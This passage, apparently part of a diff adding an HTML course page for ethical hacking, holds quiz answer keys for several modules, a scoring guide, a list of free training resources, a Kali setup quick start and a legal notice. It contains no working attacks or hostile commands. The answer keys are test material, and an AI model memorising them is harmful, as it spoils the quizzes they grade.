+<table><thead><tr><th>Q</th><th>1</th><th>2</th><th>3</th><th>4</th><th>5</th><th>6</th><th>7</th><th>8</th><th>9</th><th>10</th></tr></thead><tbody><tr><td><strong>A</strong></td><td>A</td><td>C</td><td>B</td><td>D</td><td>A</td><td>C</td><td>A</td><td>D</td><td>B</td><td>C</td></tr></tbody></table>
+
+<h3>Module 06: Password & Wireless</h3>
+<table><thead><tr><th>Q</th><th>1</th><th>2</th><th>3</th><th>4</th><th>5</th><th>6</th><th>7</th><th>8</th><th>9</th><th>10</th></tr></thead><tbody><tr><td><strong>A</strong></td><td>A</td><td>C</td><td>D</td><td>B</td><td>C</td><td>A</td><td>D</td><td>B</td><td>A</td><td>C</td></tr></tbody></table>
+
+<h3>Module 07: Defense & Forensics</h3>
+<table><thead><tr><th>Q</th><th>1</th><th>2</th><th>3</th><th>4</th><th>5</th><th>6</th><th>7</th><th>8</th><th>9</th><th>10</th></tr></thead><tbody><tr><td><strong>A</strong></td><td>C</td><td>A</td><td>D</td><td>C</td><td>B</td><td>A</td><td>D</td><td>C</td><td>A</td><td>B</td></tr></tbody></table>
+
+<h3>Module 08: Soft Skills</h3>
+<table><thead><tr><th>Q</th><th>1</th><th>2</th><th>3</th><th>4</th><th>5</th><th>6</th><th>7</th><th>8</th><th>9</th><th>10</th></tr></thead><tbody><tr><td><strong>A</strong></td><td>A</td><td>C</td><td>D</td><td>B</td><td>D</td><td>A</td><td>C</td><td>B</td><td>A</td><td>D</td></tr></tbody></table>
+
+<h3>Module 09: Budget Paths</h3>
+<table><thead><tr><th>Q</th><th>1</th><th>2</th><th>3</th><th>4</th><th>5</th><th>6</th><th>7</th><th>8</th><th>9</th><th>10</th></tr></thead><tbody><tr><td><strong>A</strong></td><td>C</td><td>D</td><td>B</td><td>C</td><td>B</td><td>C</td><td>A</td><td>C</td><td>B</td><td>B</td></tr></tbody></table>
+
+<h2>🎯 Scoring Guide</h2>
+<table><thead><tr><th>Score</th><th>Rating</th><th>Next Step</th></tr></thead><tbody><tr><td>90-100%</td><td>🏆 Mastery</td><td>Move to next module confidently</td></tr><tr><td>75-89%</td><td>✅ Proficient</td><td>Review missed questions, then advance</td></tr><tr><td>60-74%</td><td>📚 Developing</td><td>Re-study weak topics before advancing</td></tr><tr><td>Below 60%</td><td>🔄 Needs Review</td><td>Revisit the entire module before retaking</td></tr></tbody></table>
+</section>
+
+<!-- ============================================================ -->
+<!-- KEY RESOURCES & LEGAL -->
+<!-- ============================================================ -->
+<section class="module-section" id="resources">
+<div class="module-header"><h1>📚 Key Resources & Legal Notice</h1></div>
+
+<h2>Key Free Resources Used in This Course</h2>
+<table><thead><tr><th>Resource</th><th>Provider</th><th>Cost</th></tr></thead><tbody><tr><td>Kali Linux Revealed (PEN-103)</td><td>OffSec</td><td><span class="badge-free">Free</span></td></tr><tr><td>Metasploit Unleashed</td><td>OffSec</td><td><span class="badge-free">Free</span></td></tr><tr><td>SANS Cyber Aces</td><td>SANS</td><td><span class="badge-free">Free</span></td></tr><tr><td>SANS Security Resources</td><td>SANS</td><td><span class="badge-free">Free</span></td></tr><tr><td>TryHackMe</td><td>Community</td><td>Free/Paid</td></tr><tr><td>Hack The Box</td><td>Community</td><td>Free/Paid</td></tr><tr><td>OWASP Top 10</td><td>OWASP</td><td><span class="badge-free">Free</span></td></tr><tr><td>PortSwigger Web Security Academy</td><td>PortSwigger</td><td><span class="badge-free">Free</span></td></tr></tbody></table>
+
+<h2>⚡ Quick Start</h2>
+<div class="pre-header">terminal</div>
+<pre><code># 1. Download Kali Linux VM
+# https://www.kali.org/get-kali/#kali-virtual-machines
+
+# 2. Install VirtualBox (free)
+# https://www.virtualbox.org/
+
+# 3. Import Kali VM and boot up
+
+# 4. Update everything
+sudo apt update && sudo apt upgrade -y
+
+# 5. Start Module 01!</code></pre>
+
+<div class="callout callout-danger"><strong>⚠️ Legal & Ethical Notice</strong><br>All tools and techniques in this course are for <strong>educational purposes and authorized testing ONLY</strong>. Unauthorized access to computer systems is illegal. Always obtain written permission before testing. Follow the <a href="https://www.offensive-security.com/legal/">Offensive Security Code of Ethics</a>.</div>
+
+<blockquote><strong>"The only way to defend is to understand the attack."</strong> — Offensive Security Motto</blockquote>
+
+<p style="text-align:center;color:var(--text-muted);font-size:0.85rem;margin-top:2rem">Course Version 1.0 · June 2026 · <a href="https://codebuff.com">Built with Codebuff</a> · <a href="print.html">Printable Version</a></p>
+</section>
+
+</div></div>
+
+<button class="back-to-top no-print" aria-label="Back to top">↑</button>
+<script>
+// Force light mode for print page (app.js may override based on localStorage)
+localStorage.setItem('theme', 'light');
+document.documentElement.setAttribute('data-theme', 'light');
+</script>
+<script src="js/app.js"></script>
+</body>
+</html>
